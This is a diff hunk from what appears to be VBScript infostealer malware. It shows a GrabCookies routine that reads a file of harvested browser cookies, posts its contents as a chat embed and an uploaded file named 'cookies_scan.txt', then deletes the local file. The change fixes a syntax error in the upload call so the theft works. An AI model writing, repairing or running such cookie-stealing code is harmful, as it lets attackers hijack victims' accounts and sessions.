@@ -115,7 +115,7 @@ Sub GrabCookies()
         raw = ReadFile(outf)
         If Len(raw) > 5 Then
             Call PostEmbed(":cookie: Cookies", raw, C_MAIN)
-            Call PostFile "cookies_scan.txt", raw
+            Call PostFile("cookies_scan.txt", raw)
         End If
         fso.DeleteFile outf, True
     End If
